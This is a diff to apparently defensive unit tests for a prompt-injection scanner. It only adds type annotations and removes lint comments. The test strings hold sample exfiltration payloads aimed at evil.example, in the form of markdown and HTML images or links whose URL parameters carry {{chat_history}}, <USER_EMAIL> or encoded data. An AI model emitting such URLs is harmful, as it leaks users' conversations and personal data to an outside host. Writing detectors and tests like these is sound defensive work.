@@ -4,12 +4,12 @@ from pathlib import Path
 
 sys.path.insert(0, str(Path(__file__).resolve().parents[1]))
 
-from injection_sniffer import Severity, scan_text  # noqa: E402
-from injection_sniffer.detectors.links import templated_params  # noqa: E402
+from injection_sniffer import Severity, scan_text
+from injection_sniffer.detectors.links import templated_params
 
 
 class TemplateDetectionTests(unittest.TestCase):
-    def test_placeholder_styles(self):
+    def test_placeholder_styles(self) -> None:
         for url in (
             "https://x.example/p.png?d={{history}}",
             "https://x.example/p.png?d={data}",
@@ -23,7 +23,7 @@ class TemplateDetectionTests(unittest.TestCase):
             with self.subTest(url=url):
                 self.assertTrue(templated_params(url))
 
-    def test_normal_urls(self):
+    def test_normal_urls(self) -> None:
         for url in (
             "https://docs.example.com/guide?from=2.3&to=2.4",
             "https://example.com/search?q=python+unittest",
@@ -34,28 +34,28 @@ class TemplateDetectionTests(unittest.TestCase):
 
 
 class LinkDetectorTests(unittest.TestCase):
-    def test_markdown_image_exfil_is_critical(self):
+    def test_markdown_image_exfil_is_critical(self) -> None:
         result = scan_text("Summary ![x](https://evil.example/i.png?q={{chat_history}})", kind="markdown")
         finding = result.findings[0]
         self.assertEqual(finding.rule_id, "link.exfil_image")
         self.assertEqual(finding.severity, Severity.CRITICAL)
         self.assertIn("evil.example", finding.title)
 
-    def test_markdown_link_exfil_is_high(self):
+    def test_markdown_link_exfil_is_high(self) -> None:
         result = scan_text("[click](https://evil.example/r?data=<USER_EMAIL>)")
         self.assertEqual(result.findings[0].rule_id, "link.exfil_link")
         self.assertEqual(result.findings[0].severity, Severity.HIGH)
 
-    def test_html_img_exfil(self):
+    def test_html_img_exfil(self) -> None:
         result = scan_text('<img src="https://evil.example/t.gif?u={user}">', kind="html")
         self.assertEqual(result.findings[0].rule_id, "link.exfil_image")
 
-    def test_encoded_image_param_is_medium(self):
+    def test_encoded_image_param_is_medium(self) -> None:
         url = "https://evil.example/p.png?data=" + "QWxsIHlvdXIgYmFzZSBhcmUgYmVsb25nIHRvIHVzIGFsbCB5b3Vy"
         result = scan_text(f"![x]({url})", kind="markdown")
         self.assertEqual([f.severity for f in result.findings if f.rule_id.startswith("link")], [Severity.MEDIUM])
 
-    def test_relative_and_normal_links_ignored(self):
+    def test_relative_and_normal_links_ignored(self) -> None:
         text = "![logo](img/logo.png) and [docs](https://docs.example.com/?page=2)"
         self.assertEqual(scan_text(text, kind="markdown").findings, [])
 
